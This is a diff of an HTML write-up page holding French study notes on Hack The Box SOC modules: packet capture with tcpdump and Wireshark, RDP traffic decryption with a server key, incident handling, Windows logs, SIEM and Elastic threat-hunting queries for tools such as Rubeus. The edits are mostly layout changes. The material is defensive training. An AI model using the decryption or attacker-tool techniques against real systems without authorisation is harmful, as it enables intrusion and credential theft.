@@ -5772,8 +5778,8 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>les impacts possibles</li>
 </ul></li>
 </ul>
-<h2>Tcpdump : fondamentaux et filtres</h2>
-<h3>Commandes de base</h3>
+<h3>Tcpdump : fondamentaux et filtres</h3>
+<h4>Commandes de base</h4>
 <p>Vérifier si <code>tcpdump</code> est installé :</p>
 <div class="codehilite">
 <pre><span></span><code>which<span class="w"> </span>tcpdump
@@ -5801,7 +5807,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li><code>XX</code> : idem mais avec en-tête Ethernet</li>
 <li><code>v</code>, <code>vv</code>, <code>vvv</code> : verbosité croissante</li>
 </ul>
-<h3>Fichiers PCAP</h3>
+<h4>Fichiers PCAP</h4>
 <p>Écrire le trafic dans un fichier :</p>
 <div class="codehilite">
 <pre><span></span><code>sudo<span class="w"> </span>tcpdump<span class="w"> </span>-i<span class="w"> </span>eth0<span class="w"> </span>-w<span class="w"> </span>/tmp/capture.pcap
@@ -5813,7 +5819,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 </code></pre>
 </div>
 <p>(éventuellement avec <code>-nnvX</code> pour plus de détails)</p>
-<h3>Filtres BPF (Berkeley Packet Filter)</h3>
+<h4>Filtres BPF (Berkeley Packet Filter)</h4>
 <p>Filtres fréquents :</p>
 <ul>
 <li><p>Trafic impliquant un hôte précis :</p>
@@ -5879,8 +5885,8 @@ greater<span class="w"> </span><span class="m">500</span>
 </code></pre>
 </div></li>
 </ul>
-<h2>Wireshark, TShark &amp; Termshark</h2>
-<h3>Wireshark – Interface graphique</h3>
+<h3>Wireshark, TShark &amp; Termshark</h3>
+<h4>Wireshark – Interface graphique</h4>
 <p>Wireshark propose trois panneaux principaux :</p>
 <ol>
 <li><strong>Packet List</strong>
@@ -5915,7 +5921,7 @@ greater<span class="w"> </span><span class="m">500</span>
 <li><code>tcp.port != 80</code></li>
 <li>Combinaisons : <code>and</code>, <code>or</code>, <code>not</code></li>
 </ul>
-<h3>TShark</h3>
+<h4>TShark</h4>
 <p>Version CLI de Wireshark :</p>
 <ul>
 <li><p>Lister les interfaces :</p>
@@ -5940,13 +5946,13 @@ greater<span class="w"> </span><span class="m">500</span>
 </div></li>
 <li><p>Afficher Hex + ASCII : <code>x</code></p></li>
 </ul>
-<h3>Termshark</h3>
+<h4>Termshark</h4>
 <ul>
 <li>Interface en mode texte (TUI) façon Wireshark dans le terminal.</li>
 <li>Utilise les mêmes concepts que TShark / tcpdump, mais avec une interface interactive.</li>
 </ul>
-<h2>Wireshark – Usage avancé</h2>
-<h3>Plugins : Statistics &amp; Analyze</h3>
+<h3>Wireshark – Usage avancé</h3>
+<h4>Plugins : Statistics &amp; Analyze</h4>
 <ul>
 <li><strong>Statistics</strong>
 <ul>
@@ -5959,7 +5965,7 @@ greater<span class="w"> </span><span class="m">500</span>
 <li><code>Expert Info</code> : erreurs, retransmissions, problèmes de protocole…</li>
 </ul></li>
 </ul>
-<h3>Follow TCP Stream &amp; extraction de fichiers</h3>
+<h4>Follow TCP Stream &amp; extraction de fichiers</h4>
 <p>Wireshark peut <strong>reconstituer un flux TCP</strong> et en extraire le contenu :</p>
 <ol>
 <li>Clic droit sur un paquet → <em>Follow</em> → <em>TCP Stream</em></li>
@@ -5983,7 +5989,7 @@ greater<span class="w"> </span><span class="m">500</span>
 </ul></li>
 </ul>
 <p>C’est comme ça qu’on peut extraire une image contenant un “Transformer Leader” dans le lab (<code>Rise-Up.jpg</code>).</p>
-<h3>Déchiffrer RDP</h3>
+<h4>Déchiffrer RDP</h4>
 <ul>
 <li>RDP utilise généralement TLS sur le port TCP <strong>3389</strong> → trafic chiffré</li>
 <li>Avec la <strong>clé privée RSA</strong> du serveur (<code>server.key</code>), on peut donner la clé à Wireshark :
@@ -6008,7 +6014,7 @@ greater<span class="w"> </span><span class="m">500</span>
 <li>quelles actions ont été effectuées sur le serveur distant</li>
 </ul></li>
 </ul>
-<h2>Scénarios &amp; cas d’usage vus dans les labs</h2>
+<h3>Scénarios &amp; cas d’usage vus dans les labs</h3>
 <p>Les labs mettent en scène plusieurs scénarios pratiques :</p>
 <ul>
 <li>Un employé <strong>bob</strong> soupçonné de comportements malveillants</li>
@@ -6035,7 +6041,7 @@ greater<span class="w"> </span><span class="m">500</span>
 <li>exécution de commandes à distance</li>
 </ul></li>
 </ol>
-<h2>Conclusion</h2>
+<h3>Conclusion</h3>
 <p>Ce module m’a permis de :</p>
 <ul>
 <li>consolider les <strong>bases réseau</strong> (OSI/TCP/IP, TCP/UDP, principaux protocoles applicatifs)</li>
@@ -6055,7 +6061,7 @@ greater<span class="w"> </span><span class="m">500</span>
 <li>ou d’un serveur clé (<code>172.16.146.1</code>).</li>
 </ul></li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Incident Handling Process</strong></summary><div class="indented"><h2>Contexte du module</h2>
+</div></details><details class="writeup-section" id="section-incident-handling-process"><summary><strong>Incident Handling Process</strong></summary><div class="indented"><h2>Contexte du module</h2>
 <p>Dans ce module HTB Academy, je suis dans le rôle d’<strong>analyste SOC / incident handler junior</strong>.
 Objectifs principaux :</p>
 <ul>
@@ -6064,7 +6070,7 @@ Objectifs principaux :</p>
 <li>Prendre en main un <strong>outil de case management</strong> : <strong>TheHive</strong>.</li>
 <li>Travailler sur une <strong>étude de cas réaliste</strong> : la compromission d’<strong>Insight Nexus</strong> (ManageEngine + AD + GPO + exfiltration).</li>
 <li><p>Faire un peu de <strong>pratique logs / Wazuh</strong> (IOC, credential dumping, persistence, exfiltration, PowerShell malveillant, etc.).</p>
-<p><figure class="image"><a href="image%202.png"><img alt="image.png" src="image%202.png"/></a></figure></p></li>
+</li>
 </ul>
 <h2>Notions de base : événements, incidents &amp; incident handling</h2>
 <h3>Événement vs incident</h3>
@@ -6234,7 +6240,7 @@ Le Kill Chain n’est <strong>pas linéaire</strong> en pratique. Les attaquants
 <li><strong>Post-Incident Activity</strong></li>
 </ol>
 <p>C’est un <strong>cycle</strong>, pas une ligne droite. On peut revenir en arrière (ex : si des IOCs réapparaissent en Recovery → retour Investigation).</p>
-<h3>Preparation – Partie 1 : capacité &amp; documentation</h3>
+<figure class="image"><a href="/static/image/cjca/image%203.png"><img alt="Cycle de réponse à incident : préparation, détection et analyse, confinement, éradication et reprise, puis retour d’expérience. Schéma conservé des notes du module." decoding="async" height="657" loading="lazy" src="/static/image/cjca/image%203.png" width="1382"/></a><figcaption>Cycle de réponse à incident : préparation, détection et analyse, confinement, éradication et reprise, puis retour d’expérience. Schéma conservé des notes du module.</figcaption></figure><h3>Preparation – Partie 1 : capacité &amp; documentation</h3>
 <p>Objectif : <strong>être prêt</strong> avant que ça explose.</p>
 <h3>Prérequis de préparation</h3>
 <ul>
@@ -6365,7 +6371,7 @@ Le Kill Chain n’est <strong>pas linéaire</strong> en pratique. Les attaquants
 <li><strong>Réseau interne</strong> : HIDS/HIPS, firewalls locaux.</li>
 <li><strong>Endpoints</strong> : AV/EDR.</li>
 <li><p><strong>Applications</strong> : logs applicatifs, web server logs, etc.</p>
-<p><figure class="image"><a href="image%203.png"><img alt="image.png" src="image%203.png"/></a></figure></p></li>
+</li>
 </ol>
 <h3>Investigation initiale &amp; timeline</h3>
 <p>Avant de déclencher la grosse artillerie, on fait une <strong>investigation initiale</strong> :</p>
@@ -6546,7 +6552,7 @@ Sinon, on alerte l’attaquant et il peut adapter ses TTP.</li>
 </blockquote>
 <h2>Post-Incident Activity</h2>
 <p>Dernière phase : <strong>capitaliser</strong> sur l’incident.</p>
-<h3>Post-mortem &amp; lessons learned</h3>
+<figure class="image"><a href="/static/image/cjca/image%202.png"><img alt="Retour après incident : revue, enseignements et amélioration des pratiques. Schéma conservé des notes du module." decoding="async" height="1338" loading="lazy" src="/static/image/cjca/image%202.png" width="890"/></a><figcaption>Retour après incident : revue, enseignements et amélioration des pratiques. Schéma conservé des notes du module.</figcaption></figure><h3>Post-mortem &amp; lessons learned</h3>
 <ul>
 <li>Réunion avec tous les <strong>stakeholders</strong> (tech, management, legal, com, etc.).</li>
 <li>Analyse :
@@ -6955,7 +6961,7 @@ Sinon, on alerte l’attaquant et il peut adapter ses TTP.</li>
 <li>Méthodo pour <strong>décoder un PowerShell obfusqué</strong> et en sortir les <strong>IOCs</strong>.</li>
 </ul></li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Windows Event Logs &amp; Finding Evil</strong></summary><div class="indented"><p><figure class="image"><a href="../static/image/cjca/image42.png"><img alt="" src="../static/image/cjca/image42.png"/></a></figure></p>
+</div></details><details class="writeup-section" id="section-windows-event-logs-finding-evil"><summary><strong>Windows Event Logs &amp; Finding Evil</strong></summary><div class="indented"><figure class="image"><a href="../static/image/cjca/image42.png"><img alt="Illustration — Windows Event Logs &amp; Finding Evil" decoding="async" height="972" loading="lazy" src="../static/image/cjca/image42.png" width="1192"/></a></figure>
 <h2>Contexte &amp; objectifs</h2>
 <p>Ce mini-module Hack The Box montre comment exploiter les journaux Windows pour <strong>détecter, comprendre et chasser des activités malveillantes</strong> sur un poste Windows :</p>
 <ul>
@@ -7430,8 +7436,8 @@ Sinon, on alerte l’attaquant et il peut adapter ses TTP.</li>
 <li><p>Ajouter un filtre pour les events liés aux partages (<code>5142</code> ou similaire selon les fichiers), et chercher <code>\\*\PRINT</code> dans le message.</p></li>
 <li>Récupérer l’heure de l’event (<code>TimeCreated</code>) → format HH:MM:SS.</li>
 </ol>
-<p><figure class="image"><a href="../static/image/cjca/image34.png"><img alt="" src="../static/image/cjca/image34.png"/></a></figure></p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Security Monitoring &amp; SIEM Fundamentals</strong></summary><div class="indented"><h2>Contexte &amp; objectifs du module</h2>
+<figure class="image"><a href="../static/image/cjca/image34.png"><img alt="Illustration — Windows Event Logs &amp; Finding Evil" decoding="async" height="936" loading="lazy" src="../static/image/cjca/image34.png" width="1000"/></a></figure>
+</div></details><details class="writeup-section" id="section-security-monitoring-siem-fundamentals"><summary><strong>Security Monitoring &amp; SIEM Fundamentals</strong></summary><div class="indented"><h2>Contexte &amp; objectifs du module</h2>
 <p>Ce module pose les bases du travail en <strong>SOC</strong> autour de trois axes principaux :</p>
 <ul>
 <li>Comprendre ce qu’est un <strong>SIEM</strong> et son rôle dans la détection d’incidents.</li>
@@ -7440,7 +7446,7 @@ Sinon, on alerte l’attaquant et il peut adapter ses TTP.</li>
 </ul>
 <p>C’est un module très “opérationnel SOC” : beaucoup de théorie (SIEM, SOC, MITRE ATT&amp;CK) mais aussi de la pratique (KQL, dashboards, tableaux de failed logon, etc.).</p>
 <h2>SIEM – Définition, fonctionnement, bénéfices</h2>
-<p><figure class="image"><a href="../static/image/cjca/visualization16.png"><img alt="" src="../static/image/cjca/visualization16.png"/></a></figure></p>
+<figure class="image"><a href="../static/image/cjca/visualization16.png"><img alt="Illustration — Security Monitoring &amp; SIEM Fundamentals" decoding="async" height="652" loading="lazy" src="../static/image/cjca/visualization16.png" width="1888"/></a></figure>
 <h3>Qu’est-ce qu’un SIEM ?</h3>
 <p><strong>SIEM</strong> = <em>Security Information and Event Management</em>.
 C’est une solution qui :</p>
@@ -7513,7 +7519,7 @@ C’est une solution qui :</p>
 <li>Respect des <strong>obligations réglementaires</strong> (banque, santé, finance…).</li>
 </ul>
 <h2>Elastic Stack comme SIEM</h2>
-<p><figure class="image"><a href="../static/image/cjca/elastic.png"><img alt="" src="../static/image/cjca/elastic.png"/></a></figure></p>
+<figure class="image"><a href="../static/image/cjca/elastic.png"><img alt="Illustration — Security Monitoring &amp; SIEM Fundamentals" decoding="async" height="718" loading="lazy" src="../static/image/cjca/elastic.png" width="1321"/></a></figure>
 <h3>Composants de l’Elastic Stack</h3>
 <ul>
 <li><strong>Elasticsearch</strong>
@@ -7604,7 +7610,7 @@ AND @timestamp &lt;= "2023-03-06T23:59:59.999Z"
 <li>Compatibilité avec les features avancées : Elastic Security, ML, Observability.</li>
 </ul>
 <h2>SOC – Définitions, rôles &amp; maturité</h2>
-<p><figure class="image"><a href="../static/image/cjca/usecase1.png"><img alt="" src="../static/image/cjca/usecase1.png"/></a></figure></p>
+<figure class="image"><a href="../static/image/cjca/usecase1.png"><img alt="Illustration — Security Monitoring &amp; SIEM Fundamentals" decoding="async" height="720" loading="lazy" src="../static/image/cjca/usecase1.png" width="1280"/></a></figure>
 <h3>Qu’est-ce qu’un SOC ?</h3>
 <p>Un <strong>Security Operations Center</strong> est une équipe (et souvent un lieu) dédiée à :</p>
 <ul>
@@ -8022,8 +8028,8 @@ AND winlog.channel.keyword: Security
 </ul></li>
 </ul></li>
 </ol>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Introduction to Threat Hunting &amp; Hunting With Elastic</strong></summary><div class="indented"><h2>Threat Hunting Fundamentals</h2>
-<p><figure class="image"><a href="../static/image/cjca/cti.png"><img alt="" src="../static/image/cjca/cti.png"/></a></figure></p>
+</div></details><details class="writeup-section" id="section-introduction-to-threat-hunting-hunting-with-elastic"><summary><strong>Introduction to Threat Hunting &amp; Hunting With Elastic</strong></summary><div class="indented"><h2>Threat Hunting Fundamentals</h2>
+<figure class="image"><a href="../static/image/cjca/cti.png"><img alt="Illustration — Introduction to Threat Hunting &amp; Hunting With Elastic" decoding="async" height="229" loading="lazy" src="../static/image/cjca/cti.png" width="502"/></a></figure>
 <h3>Définition &amp; objectifs</h3>
 <ul>
 <li>Le <strong>dwell time</strong> (temps entre compromission et détection) se compte souvent en <strong>semaines</strong> voire en <strong>mois</strong>.</li>
@@ -8450,7 +8456,7 @@ AND source.ip:192.168.28.130
 <p>Réponse Stuxbot Q3 : PowerView</p>
 </blockquote>
 <h2>Skills Assessment – Hunting For Stuxbot (Round 2)</h2>
-<p>Nouvelle itération de Stuxbot, nouvelles TTPs :</p>
+<p class="source-note">Les notes d’origine décrivent la méthode de recherche pour ces trois exercices, mais ne consignent pas les réponses finales.</p><p>Nouvelle itération de Stuxbot, nouvelles TTPs :</p>
 <ol>
 <li>Dépôt d’outils dans <code>C:\Users\Public</code>.</li>
 <li>Persistance via <strong>registry Run keys</strong>.</li>
@@ -8462,14 +8468,14 @@ AND source.ip:192.168.28.130
 <div class="codehilite"><pre><code>event.code:11 AND message:"C:\\Users\\Public*" AND file.name:R*
 
 </code></pre></div>
-<p>En filtrant et en examinant l’événement où un outil type <code>Rubeus.exe</code> est transféré, on regarde le champ <strong><code>user.name</code></strong> :</p>
+<p>En filtrant et en examinant l’événement où un outil type <code>Rubeus.exe</code> est transféré, on regarde le champ <strong><code>user.name</code></strong> .</p>
 <h3>Hunt 2 – Registry Run Keys / Startup Folder</h3>
 <p>Objectif : trouver la <strong>première</strong> persistance par clé de registre (Run key) et donner la valeur de <code>registry.value</code>.</p>
 <p>Approche (ID Sysmon 13 pour les modifications de registre) : (<a href="https://janprats.com/blog/tech_stack/elastic_threathunting.html?utm_source=chatgpt.com">janprats.com</a>)</p>
 <div class="codehilite"><pre><code>event.code:13 AND registry.path:*\\Run\\*
 
 </code></pre></div>
-<p>En triant par temps et en regardant la <strong>première</strong> entrée de persistance (créée par <code>powershell.exe</code>), on trouve une valeur “aléatoire” :</p>
+<p>En triant par temps et en regardant la <strong>première</strong> entrée de persistance (créée par <code>powershell.exe</code>), on trouve une valeur “aléatoire” .</p>
 <h3>Hunt 3 – PowerShell Remoting vers DC1</h3>
 <p>Objectif : identifier l’utilisateur (<code>winlog.user.name</code>) utilisé pour du <strong>PowerShell Remoting</strong> vers <strong>DC1</strong>.</p>
 <p>On peut utiliser les logs de Script Block (event 4104) : (<a href="https://janprats.com/blog/tech_stack/elastic_threathunting.html?utm_source=chatgpt.com">janprats.com</a>)</p>
@@ -8478,77 +8484,8 @@ AND source.ip:192.168.28.130
 </code></pre></div>
 </div></details></div></article></section>
 </main>
-<footer class="footer">© 2025 c4tz — dark minimal</footer>
 </div>
 </div>
-<nav aria-label="Navigation mobile" class="mobile-nav">
-<a href="/about.html"><span>abouts</span></a>
-<a href="/portfolio.html"><span>project</span></a>
-<a href="/research.html"><span>research</span></a>
-<a class="active" aria-current="page" href="/writeup.html"><span>writeup</span></a>
-</nav>
-<script>
-(function(){
-  // 2) rewrite image links to static/image/
-  document.querySelectorAll('.prose img').forEach(function(img){
-    var src = img.getAttribute('src')||'';
-    if(/^image(%20|\s|%[\dA-Fa-f]{2}|)\d*\.png$/.test(src) || /^image\.png$/.test(src)){
-      try{
-        img.src = 'static/image/' + decodeURIComponent(src);
-      }catch(e){
-        img.src = 'static/image/' + src;
-      }
-    }
-  });
-  // convert <a href="image X.png"> wrappers too
-  document.querySelectorAll('.prose a[href]').forEach(function(a){
-    var href = a.getAttribute('href')||'';
-    if(/^image(%20|\s|%[\dA-Fa-f]{2}|)\d*\.png$/.test(href) || /^image\.png$/.test(href)){
-      try{
-        a.setAttribute('href','static/image/' + decodeURIComponent(href));
-      }catch(e){
-        a.setAttribute('href','static/image/' + href);
-      }
-    }
-  });
-
-  // 1) convert pseudo-markdown inside <pre><code> when it's actually prose
-  function looksLikeProse(text){
-    var codeChars = /[{};<>\[\]\(\);=]/;
-    var hasHeadings = /(^|\n)\s*#{2,4}\s+/m.test(text);
-    var manyWords = (text.match(/\w+/g)||[]).length > 40;
-    var fewCode = !codeChars.test(text);
-    // markers 'spl', 'powershell' suggest real code; don't convert
-    var isRealCode = /(powershell|spl|cmd\.exe|regex|C:\\|SELECT|curl|http:|https:)/i.test(text);
-    return (hasHeadings || manyWords) && fewCode && !isRealCode;
-  }
-
-  document.querySelectorAll('.prose pre code').forEach(function(code){
-    var text = code.textContent;
-    if(looksLikeProse(text)){
-      var parentPre = code.closest('pre');
-      var container = document.createElement('div');
-      container.className = 'converted-prose';
-      // basic markdown to HTML
-      text.split(/\n{2,}/).forEach(function(block){
-        if(/^\s*####\s+/.test(block)){ var el=document.createElement('h4'); el.textContent=block.replace(/^\s*####\s+/, ''); container.appendChild(el); return;}
-        if(/^\s*###\s+/.test(block)){ var el=document.createElement('h3'); el.textContent=block.replace(/^\s*###\s+/, ''); container.appendChild(el); return;}
-        if(/^\s*##\s+/.test(block)){ var el=document.createElement('h2'); el.textContent=block.replace(/^\s*##\s+/, ''); container.appendChild(el); return;}
-        if(/^\s*-\s+|\*\s+/.test(block)){ // list
-          var ul=document.createElement('ul');
-          block.split(/\n/).forEach(function(line){
-            var m=line.match(/^\s*(?:-|\*)\s+(.*)$/); if(m){ var li=document.createElement('li'); li.textContent=m[1]; ul.appendChild(li); }
-          });
-          container.appendChild(ul); return;
-        }
-        if(/^\s*---\s*$/.test(block)){ container.appendChild(document.createElement('hr')); return; }
-        // paragraph
-        var p = document.createElement('p'); p.textContent = block.trim(); container.appendChild(p);
-      });
-      parentPre.replaceWith(container);
-    }
-  });
-})();</script>
-  <script src="/static/js/page-transition.js" defer></script>
+<script defer="" src="/static/js/article-reading.js?v=20261206-1"></script><script defer src="/static/js/page-transition.js?v=20261206-1"></script>
 </body>
 </html>
